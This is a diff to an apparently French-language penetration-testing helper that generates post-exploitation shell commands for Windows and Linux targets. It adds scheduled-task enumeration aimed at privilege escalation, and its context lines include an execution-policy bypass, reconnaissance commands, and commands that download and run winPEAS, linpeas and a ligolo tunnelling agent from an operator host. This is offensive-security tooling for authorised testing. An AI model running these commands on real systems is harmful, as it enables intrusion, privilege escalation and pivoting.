@@ -200,6 +200,8 @@ function shellCommands() {
   if (shellOs() === "windows") return [
     ["Qui suis-je", "whoami /all & hostname & ipconfig", "Utilisateur, privilèges (SeImpersonate…), réseau"],
     ["PowerShell", "powershell -nop -ep bypass", "Passer de cmd à PowerShell"],
+    ["Tâches planifiées", `schtasks /query /fo csv /v | findstr /v /i /l "\\\\Microsoft\\\\Windows"`,
+      "Tâches hors Windows, avec leur commande et leur compte. Vérifie ensuite avec icacls si tu peux modifier le programme lancé"],
     ["winPEAS", `powershell -c "iwr -UseBasicParsing ${base}/winPEASx64.exe -OutFile $env:TEMP\\wp.exe; & $env:TEMP\\wp.exe"`,
       `Télécharge winPEAS depuis « Servir linpeas/winpeas » (${base}) et le lance`],
     ["ligolo agent", `powershell -c "iwr -UseBasicParsing ${base}/agent.exe -OutFile $env:TEMP\\agent.exe; `
@@ -217,6 +219,7 @@ function shellCommands() {
     ["PTY script", "script -qc /bin/bash /dev/null", "Si python3 n'est pas sur la cible"],
     ["2. TERM + taille", `export TERM=xterm-256color SHELL=/bin/bash; stty rows ${rows} cols ${cols}`, "Couleurs, clear, nano/vim à la bonne taille (après le PTY)"],
     ["Qui suis-je", "id; hostname; uname -a; (ip -br a || ifconfig) 2>/dev/null; sudo -n -l 2>/dev/null", "Utilisateur, groupes, noyau, réseau, sudo sans mot de passe"],
+    ...(S.reg.shell_extra || []),
     ["linpeas", `(curl -fso /tmp/linpeas.sh ${base}/linpeas.sh || wget -qO /tmp/linpeas.sh ${base}/linpeas.sh) && chmod +x /tmp/linpeas.sh`
       + ` && echo '[+] pret, a lancer : /tmp/linpeas.sh' || echo '[!] echec du telechargement : ${base}/linpeas.sh'`,
       `Télécharge linpeas dans /tmp depuis « Servir linpeas/winpeas » (${base}) et le rend exécutable, sans le lancer. Tape ensuite /tmp/linpeas.sh (ou sh /tmp/linpeas.sh si /tmp est monté noexec), puis filtre avec Importants`],
